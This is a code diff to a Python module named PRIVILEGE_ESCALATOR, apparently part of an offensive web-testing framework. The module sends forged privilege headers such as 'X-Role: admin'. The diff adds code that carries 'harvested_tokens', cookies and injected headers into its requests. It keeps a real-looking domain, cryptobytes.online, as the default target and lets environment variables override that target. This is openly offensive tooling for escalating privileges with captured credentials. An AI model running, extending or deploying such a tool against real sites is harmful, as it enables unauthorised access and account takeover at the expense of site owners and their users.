@@ -11,6 +11,7 @@ import concurrent.futures
 from datetime import datetime, timezone
 import inspect
 import json
+import os
 from pathlib import Path
 from typing import Any
 
@@ -35,7 +36,7 @@ except ImportError:
 
 
 MODULE = "PRIVILEGE_ESCALATOR"
-VERSION = "5.2"
+VERSION = "5.3"
 
 PRIVILEGE_HEADERS: list[dict[str, str]] = [
     {"X-Role": "admin"},
@@ -112,7 +113,12 @@ class _AsyncHttpFallbackTransport:
 
 
 def _evidence_dir() -> Path:
-    path = Path("nexus_evidence")
+    raw = (
+        os.getenv("ORION_EVIDENCE_DIR")
+        or os.getenv("NEXUS_EVIDENCE_DIR")
+        or "orion_evidence"
+    ).strip()
+    path = Path(raw or "orion_evidence")
     path.mkdir(parents=True, exist_ok=True)
     return path
 
@@ -225,8 +231,14 @@ class PrivilegeEscalator:
 
     def _get_injected_headers(self) -> dict[str, str]:
         headers: dict[str, str] = {}
-        active_headers = self.shared_context.get("active_headers") or {}
-        headers.update({str(k): str(v) for k, v in active_headers.items()})
+        for source_key in ("headers", "active_headers"):
+            src = self.shared_context.get(source_key) or {}
+            if isinstance(src, dict):
+                headers.update({str(k): str(v) for k, v in src.items()})
+
+        cookies = self.shared_context.get("cookies")
+        if isinstance(cookies, dict) and cookies and "Cookie" not in headers and "cookie" not in headers:
+            headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in cookies.items())
 
         harvested_tokens = self.shared_context.get("harvested_tokens") or []
         if harvested_tokens and "Authorization" not in headers:
@@ -331,12 +343,17 @@ async def run_privilege_escalator(
     shared_context: dict[str, Any] | None = None,
     **kwargs: Any,
 ) -> dict[str, Any]:
+    default_target = (
+        os.getenv("ORION_TARGET_URL")
+        or os.getenv("NEXUS_TARGET_URL")
+        or "https://cryptobytes.online"
+    )
     resolved_target = (
         target_url
         or kwargs.get("target")
         or kwargs.get("target_url")
         or (cognitive_operator if isinstance(cognitive_operator, str) else "")
-        or "https://cryptobytes.online"
+        or default_target
     )
     escalator = PrivilegeEscalator(resolved_target, shared_context)
     return await escalator.run_async()
@@ -353,13 +370,14 @@ def run(input_data: dict[str, Any] | None = None) -> dict[str, Any]:
     if not target:
         return {"status": "error", "module": MODULE, "error": "Missing target URL."}
 
-    shared_context = (
+    shared_context = dict(
         payload.get("shared_context")
         if isinstance(payload.get("shared_context"), dict)
         else {}
     )
-    if "endpoints" not in shared_context and isinstance(payload.get("endpoints"), list):
-        shared_context = {**shared_context, "endpoints": payload["endpoints"]}
+    for key in ("endpoints", "cookies", "headers", "active_headers", "harvested_tokens"):
+        if key not in shared_context and key in payload:
+            shared_context[key] = payload[key]
 
     try:
         return _run_coro(run_privilege_escalator(target_url=target, shared_context=shared_context))
